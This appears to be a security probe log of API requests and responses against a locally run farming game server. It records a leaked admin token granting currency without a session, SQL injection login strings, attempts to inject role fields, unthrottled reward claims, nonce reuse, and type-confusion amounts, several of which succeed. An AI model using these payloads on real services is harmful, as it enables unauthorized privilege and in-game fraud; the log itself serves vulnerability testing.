@@ -1,0 +1,139 @@
+======================================================================
+MISC PROBE RUN started_at=1798049073.117874
+
+### login guest G1 (victim session)
+POST http://127.0.0.1:8791/api/login
+PAYLOAD: {"guest": true}
+STATUS: 200
+RESPONSE: {"ok": true, "user": "guest-c28ee9", "role": "player", "coins": 50, "gems": 0, "level": 1, "inventory": ["新手干草叉"]}
+G1 user = guest-c28ee9
+
+### G1 state before token-only grant
+GET http://127.0.0.1:8791/api/state
+STATUS: 200
+RESPONSE: {"user": "guest-c28ee9", "role": "player", "coins": 50, "gems": 0, "level": 1, "inventory": ["新手干草叉"], "banned": false, "cooldown_remaining": 0.0, "task_cooldown_remaining": 0.0}
+
+### M1 admin grant using ONLY leaked X-Admin-Token, NO cookie at all
+POST http://127.0.0.1:8791/api/admin/grant
+HEADERS: {"X-Admin-Token": "cr_admin_7d1e9b3a5c2f"}
+PAYLOAD: {"username": "guest-c28ee9", "coins": 50000, "gems": 500}
+STATUS: 200
+RESPONSE: {"ok": true, "granted": {"username": "guest-c28ee9", "coins": 50050, "gems": 500}}
+
+### G1 state AFTER token-only grant (same session)
+GET http://127.0.0.1:8791/api/state
+STATUS: 200
+RESPONSE: {"user": "guest-c28ee9", "role": "player", "coins": 50050, "gems": 500, "level": 101, "inventory": ["新手干草叉"], "banned": false, "cooldown_remaining": 0.0, "task_cooldown_remaining": 0.0}
+
+### M2 negative control: X-Admin-Token = leaked SIGN_KEY (client JS secret) instead of admin token
+POST http://127.0.0.1:8791/api/admin/grant
+HEADERS: {"X-Admin-Token": "cr_live_sign_9f2c4b7e1a6d"}
+PAYLOAD: {"username": "guest-c28ee9", "coins": 1, "gems": 1}
+STATUS: 403
+RESPONSE: {"error": "admin token required"}
+
+### M3 admin grant with extra role=admin field
+POST http://127.0.0.1:8791/api/admin/grant
+HEADERS: {"X-Admin-Token": "cr_admin_7d1e9b3a5c2f"}
+PAYLOAD: {"username": "guest-c28ee9", "coins": 0, "gems": 0, "role": "admin"}
+STATUS: 200
+RESPONSE: {"ok": true, "granted": {"username": "guest-c28ee9", "coins": 50050, "gems": 500}}
+
+### G1 state after M3 (did role change?)
+GET http://127.0.0.1:8791/api/state
+STATUS: 200
+RESPONSE: {"user": "guest-c28ee9", "role": "player", "coins": 50050, "gems": 500, "level": 101, "inventory": ["新手干草叉"], "banned": false, "cooldown_remaining": 0.0, "task_cooldown_remaining": 0.0}
+
+### M4 guest login with injected role/coins/gems/level fields
+POST http://127.0.0.1:8791/api/login
+PAYLOAD: {"guest": true, "role": "admin", "coins": 999999, "gems": 999, "level": 99}
+STATUS: 200
+RESPONSE: {"ok": true, "user": "guest-5d4a5c", "role": "player", "coins": 50, "gems": 0, "level": 1, "inventory": ["新手干草叉"]}
+
+### state after M4
+GET http://127.0.0.1:8791/api/state
+STATUS: 200
+RESPONSE: {"user": "guest-5d4a5c", "role": "player", "coins": 50, "gems": 0, "level": 1, "inventory": ["新手干草叉"], "banned": false, "cooldown_remaining": 0.0, "task_cooldown_remaining": 0.0}
+
+### M5a SQLi login admin / ' OR '1'='1
+POST http://127.0.0.1:8791/api/login
+PAYLOAD: {"username": "admin", "password": "' OR '1'='1"}
+STATUS: 401
+RESPONSE: {"error": "wrong password"}
+
+### M5b SQLi login admin' --
+POST http://127.0.0.1:8791/api/login
+PAYLOAD: {"username": "admin' --", "password": "x"}
+STATUS: 404
+RESPONSE: {"error": "user not found"}
+
+### M5c wrong password for admin (negative control)
+POST http://127.0.0.1:8791/api/login
+PAYLOAD: {"username": "admin", "password": "wrong_password_123"}
+STATUS: 401
+RESPONSE: {"error": "wrong password"}
+
+### login guest for task-rate test
+POST http://127.0.0.1:8791/api/login
+PAYLOAD: {"guest": true}
+STATUS: 200
+RESPONSE: {"ok": true, "user": "guest-47bf93", "role": "player", "coins": 50, "gems": 0, "level": 1, "inventory": ["新手干草叉"]}
+
+### M6 30x rapid /api/task/claim in 0.092s -> 30/30 returned 200; last=(200, '{"ok": true, "task": "daily_harvest", "reward": 50, "coins": 1550, "level": 4}')
+
+### state after 30 task claims
+GET http://127.0.0.1:8791/api/state
+STATUS: 200
+RESPONSE: {"user": "guest-47bf93", "role": "player", "coins": 1550, "gems": 0, "level": 4, "inventory": ["新手干草叉"], "banned": false, "cooldown_remaining": 0.0, "task_cooldown_remaining": 0.0}
+
+### M7a GET /api/nonce anonymous
+GET http://127.0.0.1:8791/api/nonce
+STATUS: 200
+RESPONSE: {"nonce": "c59cfe61a2b813bec41c4a04432bbf12", "ttl": 120}
+
+### M7b GET /api/nonce anonymous again (unique?)
+GET http://127.0.0.1:8791/api/nonce
+STATUS: 200
+RESPONSE: {"nonce": "486661cbeb983a974132d008aa85ad61", "ttl": 120}
+
+### M7c GET /api/nonce with guest session
+GET http://127.0.0.1:8791/api/nonce
+STATUS: 200
+RESPONSE: {"nonce": "a6b4219f95a587d4cd7b286667fae96b", "ttl": 120}
+
+### M7d task claim #1 WITH nonce from /api/nonce
+POST http://127.0.0.1:8791/api/task/claim
+RAW: {"task": "daily_harvest", "ts": 1700000111, "nonce": "a6b4219f95a587d4cd7b286667fae96b"}
+STATUS: 200
+RESPONSE: {"ok": true, "task": "daily_harvest", "reward": 50, "coins": 1600, "level": 4}
+
+### M7e task claim #2 SAME nonce reused (nonce single-use?)
+POST http://127.0.0.1:8791/api/task/claim
+RAW: {"task": "daily_harvest", "ts": 1700000111, "nonce": "a6b4219f95a587d4cd7b286667fae96b"}
+STATUS: 200
+RESPONSE: {"ok": true, "task": "daily_harvest", "reward": 50, "coins": 1650, "level": 4}
+
+### M7f task claim WITHOUT any nonce (is nonce required at all?)
+POST http://127.0.0.1:8791/api/task/claim
+PAYLOAD: {"task": "daily_harvest", "ts": 1700000222}
+STATUS: 200
+RESPONSE: {"ok": true, "task": "daily_harvest", "reward": 50, "coins": 1700, "level": 4}
+
+### M8 batch amount as JSON string '1234567'
+POST http://127.0.0.1:8791/api/claim/batch
+PAYLOAD: {"items": [{"kind": "coins", "amount": "1234567"}]}
+STATUS: 200
+RESPONSE: {"ok": true, "applied": 1, "coins": 1284617, "gems": 500, "level": 2570}
+
+### M9 batch gems amount float 2.5
+POST http://127.0.0.1:8791/api/claim/batch
+PAYLOAD: {"items": [{"kind": "gems", "amount": 2.5}]}
+STATUS: 200
+RESPONSE: {"ok": true, "applied": 1, "coins": 1284617, "gems": 502, "level": 2570}
+
+### state final (op4)
+GET http://127.0.0.1:8791/api/state
+STATUS: 200
+RESPONSE: {"user": "guest-47bf93", "role": "player", "coins": 1700, "gems": 0, "level": 4, "inventory": ["新手干草叉"], "banned": false, "cooldown_remaining": 0.0, "task_cooldown_remaining": 0.0}
+
+DONE
